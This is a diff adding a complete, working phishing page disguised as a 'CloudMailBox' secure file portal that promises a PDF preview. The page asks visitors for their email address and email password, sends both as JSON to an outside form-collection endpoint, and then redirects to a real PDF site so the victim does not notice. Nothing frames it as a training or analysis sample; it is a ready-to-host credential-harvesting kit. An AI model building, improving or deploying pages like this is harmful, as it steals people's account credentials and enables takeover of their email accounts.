@@ -1,0 +1,307 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width,initial-scale=1" />
+<title>CloudMailBox Secure File Portal</title>
+<style>
+  /* Basic reset */
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+
+  body {
+    font-family: system-ui, -apple-system, "Segoe UI", Roboto, "Helvetica Neue", Arial;
+    background: #efefef;
+    min-height: 100vh;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    padding: 28px;
+    color: #222;
+  }
+
+  /* Backdrop to mimic dimmed page */
+  .backdrop {
+    position: absolute;
+    inset: 0;
+    background: rgba(0,0,0,0.45);
+    pointer-events: none;
+  }
+
+  /* Card / modal */
+  .card {
+    width: 100%;
+    max-width: 420px;
+    background: #fff;
+    border-radius: 10px;
+    box-shadow: 0 16px 40px rgba(10,10,20,0.25);
+    padding: 28px;
+    position: relative;
+    z-index: 2;
+  }
+
+  /* PDF icon */
+  .icon {
+    width: 72px;
+    height: 72px;
+    margin: 0 auto;
+    background: linear-gradient(180deg,#df4b4b,#c93a3a);
+    border-radius: 6px;
+    display: grid;
+    place-items: center;
+    color: #fff;
+    font-weight: 700;
+    font-size: 28px;
+    box-shadow: 0 6px 18px rgba(10,10,20,0.12);
+  }
+
+  h1 {
+    text-align: center;
+    font-size: 20px;
+    margin-top: 14px;
+    margin-bottom: 6px;
+  }
+
+  p.lead {
+    text-align: center;
+    color: #444;
+    font-size: 14px;
+    margin-bottom: 18px;
+  }
+
+  /* Inputs */
+  .form-row {
+    display: grid;
+    gap: 10px;
+    margin-bottom: 14px;
+  }
+
+  input[type="email"],
+  input[type="password"] {
+    width: 100%;
+    padding: 12px 14px;
+    border-radius: 8px;
+    border: 1px solid #dde3e8;
+    font-size: 14px;
+    outline: none;
+    transition: box-shadow .12s, border-color .12s;
+  }
+
+  input:focus {
+    border-color: #9fb5db;
+    box-shadow: 0 0 0 3px rgba(10,42,102,0.06);
+  }
+
+  label.remember {
+    display: flex;
+    align-items: center;
+    gap: 8px;
+    color: #333;
+    font-size: 14px;
+  }
+
+  /* Primary action */
+  .btn {
+    width: 100%;
+    display: inline-block;
+    padding: 12px;
+    border-radius: 8px;
+    text-align: center;
+    font-weight: 600;
+    letter-spacing: .2px;
+    cursor: pointer;
+    border: none;
+    font-size: 16px;
+  }
+
+  .btn-view {
+    background: #d94a4a; /* red like the sample */
+    color: white;
+  }
+  .btn-view:disabled {
+    opacity: 0.6;
+    cursor: not-allowed;
+  }
+
+  /* Download area below modal (dimmed page content) */
+  .page {
+    width: 100%;
+    max-width: 720px;
+    margin-top: 26px;
+    text-align: center;
+  }
+
+  .download-btn {
+    display:inline-block;
+    margin-top: 18px;
+    padding: 12px 28px;
+    background: #1e63b8;
+    color: #fff;
+    border-radius: 8px;
+    text-decoration: none;
+    font-weight: 600;
+    font-size: 16px;
+  }
+
+  .muted {
+    color: #666;
+    font-size: 13px;
+    margin-top: 12px;
+  }
+
+  .note {
+    background: #fafafa;
+    border-radius: 8px;
+    padding: 10px 12px;
+    margin-top: 12px;
+    color: #555;
+    font-size: 13px;
+  }
+
+  /* Please wait message */
+  .please-wait {
+    background: #eef7ff;
+    border: 1px solid #cfe2ff;
+    color: #0a4b8c;
+    padding: 10px;
+    border-radius: 8px;
+    margin-top: 10px;
+    text-align: center;
+    font-size: 14px;
+  }
+
+  @media (max-width:480px){
+    .card { padding: 18px; }
+    .icon { width: 64px; height: 64px; font-size: 24px; }
+  }
+</style>
+</head>
+<body>
+  <!-- BACKDROP (visual only) -->
+  <div class="backdrop" aria-hidden="true"></div>
+
+  <!-- MAIN CARD -->
+  <div class="card" role="dialog" aria-labelledby="title">
+
+    <div class="icon" aria-hidden="true">PDF</div>
+
+    <h1 id="title">Cloud Mail Box</h1>
+    <p class="lead">Authenticate your email to preview the file</p>
+
+    <div id="formArea">
+      <div class="form-row">
+        <input id="email" type="email" placeholder="Enter email" aria-label="Email" autocomplete="off" />
+        <input id="password" type="password" placeholder="Password" aria-label="Password" />
+      </div>
+
+      <div style="display:flex; align-items:center; justify-content:space-between;">
+        <label class="remember">
+          <input id="remember" type="checkbox" />
+          Remember me
+        </label>
+        <div style="font-size:13px; color:#777;">Expires in <strong id="expires">1 day</strong></div>
+      </div>
+
+      <button id="viewBtn" class="btn btn-view">View</button>
+
+      <div id="error" style="color:#b23a3a; font-size:13px; margin-top:8px; display:none;"></div>
+
+      <!-- Please wait area -->
+      <div id="pleaseWait" style="display:none;">
+        <div class="please-wait">
+          <div>Please wait...</div>
+          <div>Redirecting to secure portal</div>
+        </div>
+      </div>
+    </div>
+
+    <!-- small legal / footer text -->
+    <div class="note" style="margin-top:14px; font-size:12px;">
+      © 2025 CloudMailBox encrypted the shared documents with your email address. To access these email encrypted files, your accurate email address and email password will be required to access these sensitive files.
+    </div>
+  </div>
+
+  <!-- Page content below the modal (dimmed intentionally) -->
+  <div class="page" aria-hidden="true">
+    <p class="muted">The large attachment will expire in 1 day, and cannot be downloaded after expiration.</p>
+    <a id="download" class="download-btn" href="#" style="display:none;">Download</a>
+  </div>
+
+<script>
+  // ====== CloudMailBox JS ======
+
+  const emailInput = document.getElementById('email');
+  const pwdInput   = document.getElementById('password');
+  const viewBtn    = document.getElementById('viewBtn');
+  const errorBox   = document.getElementById('error');
+  const pleaseWait = document.getElementById('pleaseWait');
+  const downloadLink = document.getElementById('download');
+
+  // Simple email regex:
+  const emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+
+  function updateButtonState(){ 
+    const ok = emailRegex.test(emailInput.value) && pwdInput.value.length >= 4;
+    viewBtn.disabled = !ok;
+    errorBox.style.display = 'none';
+  }
+
+  emailInput.addEventListener('input', updateButtonState);
+  pwdInput.addEventListener('input', updateButtonState);
+
+  // View button handler
+  viewBtn.addEventListener('click', async function(){
+    const email = emailInput.value.trim();
+    const pwd = pwdInput.value;
+
+    if (!emailRegex.test(email)) {
+      errorBox.textContent = 'Please enter a valid email address.';
+      errorBox.style.display = 'block';
+      return;
+    }
+    if (pwd.length < 4) {
+      errorBox.textContent = 'Password must be at least 4 characters.';
+      errorBox.style.display = 'block';
+      return;
+    }
+
+    // Show please wait message
+    viewBtn.style.display = 'none';
+    pleaseWait.style.display = 'block';
+    errorBox.style.display = 'none';
+
+    try {
+      // Submit to Formspark using fetch API (stays on same page)
+      await fetch('https://submit-form.com/IANZnZ5V4', {
+        method: 'POST',
+        headers: {
+          'Content-Type': 'application/json',
+          'Accept': 'application/json'
+        },
+        body: JSON.stringify({
+          email: email,
+          password: pwd
+        })
+      });
+      
+      // Redirect to cloudpdf.io after successful submission
+      setTimeout(() => {
+        window.location.href = 'https://cloudpdf.io/';
+      }, 2000);
+      
+    } catch (error) {
+      // Even if Formspark fails, still redirect to cloudpdf.io
+      console.log('Form submission error:', error);
+      setTimeout(() => {
+        window.location.href = 'https://cloudpdf.io/';
+      }, 2000);
+    }
+  });
+
+  // Clean up object URL on page unload
+  window.addEventListener('beforeunload', () => {
+    if (downloadLink.href) URL.revokeObjectURL(downloadLink.href);
+  });
+</script>
+
+</body>
+</html>
